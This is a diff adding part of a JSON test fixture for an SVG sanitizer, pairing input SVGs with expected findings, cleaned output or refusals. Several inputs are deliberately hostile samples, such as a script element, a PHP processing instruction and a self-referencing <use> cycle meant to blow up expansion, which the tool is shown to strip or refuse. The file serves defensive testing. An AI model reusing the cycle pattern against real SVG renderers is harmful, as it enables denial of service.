+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<use> href 'héllo'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><title>Привіт ✓</title><a href=\"https://приклад.укр/\" /><use /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:pi-inside-and-case",
+      "input": "<?XML-stylesheet href='a.css'?><svg xmlns=\"http://www.w3.org/2000/svg\"><?php echo 1 ?><rect width='1'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "processing instruction <?XML-stylesheet href='a.css'?>",
+          "processing instruction <?php echo 1 ?>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "processing instruction <?XML-stylesheet href='a.css'?>",
+          "processing instruction <?php echo 1 ?>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:plain-doctype",
+      "input": "<!DOCTYPE svg PUBLIC '-//W3C//DTD SVG 1.1//EN' 'http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd'><svg xmlns=\"http://www.w3.org/2000/svg\"/>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "doctype"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "doctype"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:repr-quotes",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a href=\"it's\"><rect width='1'/></a><a href='say \"hi\" it&apos;s'/><a href='back\\slash'/></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<a> href \"it's\"",
+          "<a> href 'say \"hi\" it\\'s'",
+          "<a> href 'back\\\\slash'"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<a> href \"it's\"",
+          "<a> href 'say \"hi\" it\\'s'",
+          "<a> href 'back\\\\slash'"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><a><rect width=\"1\" /></a><a /><a /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:size-ok",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" width=' 100.5px ' height='10'><rect width='1'/></svg>",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" width=\" 100.5px \" height=\"10\"><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:size-percent",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" width='100%' height='1.2.3'><rect width='1'/></svg>",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"100%\" height=\"1.2.3\"><rect width=\"1\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:size-px-over",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" width='20000px'><rect width='1'/></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: size over 16384 px (20000px x None)"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "size over 16384 px (20000px x None)"
+      }
+    },
+    {
+      "name": "parity:style-cdata",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style><![CDATA[ .a > .b { fill: red } ]]></style></svg>",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><style> .a &gt; .b { fill: red } </style></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:tail-dropped",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g>a<script>x</script>b<rect width='1'/>c<foo/>d</g></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "element <script>",
+          "element <foo>"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "element <script>",
+          "element <foo>"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g>a<rect width=\"1\" />c</g></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:trailing-newlines",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"/>\n\n",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" />\n",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:unparsable",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: does not parse: mismatched tag: line 1, column 45"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "does not parse: mismatched tag: line 1, column 45"
+      }
+    },
+    {
+      "name": "parity:use-cycle",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\"><g id='a'><use href='#b'/></g><g id='b'><use href='#a'/></g></svg>",
+      "check": {
+        "status": "refused",
+        "findings": [
+          "refused: <use> expands to over 10000 elements"
+        ]
+      },
+      "fix": {
+        "status": "refused",
+        "removed": [],
+        "output": null,
+        "error": "<use> expands to over 10000 elements"
+      }
+    },
+    {
+      "name": "parity:use-small",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><defs><circle id='c' r='1'/></defs><use href='#c'/><use xlink:href='#c'/></svg>",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\"><defs><circle id=\"c\" r=\"1\" /></defs><use href=\"#c\" /><use xlink:href=\"#c\" /></svg>",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:xml-decl-only",
+      "input": "<?xml version='1.0' encoding='UTF-8'?>\n<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width='1'/></svg>\n",
+      "check": {
+        "status": "clean",
+        "findings": []
+      },
+      "fix": {
+        "status": "clean",
+        "removed": [],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\"><rect width=\"1\" /></svg>\n",
+        "error": null
+      }
+    },
+    {
+      "name": "parity:xml-space-lang",
+      "input": "<svg xmlns=\"http://www.w3.org/2000/svg\" xml:space='preserve' xml:lang='uk' lang='uk'><text xml:base='/x'>t</text></svg>",
+      "check": {
+        "status": "findings",
+        "findings": [
+          "<text> attribute {http://www.w3.org/XML/1998/namespace}base"
+        ]
+      },
+      "fix": {
+        "status": "fixed",
+        "removed": [
+          "<text> attribute {http://www.w3.org/XML/1998/namespace}base"
+        ],
+        "output": "<svg xmlns=\"http://www.w3.org/2000/svg\" xml:space=\"preserve\" xml:lang=\"uk\" lang=\"uk\"><text>t</text></svg>",
+        "error": null
+      }
+    }
+  ]
+}
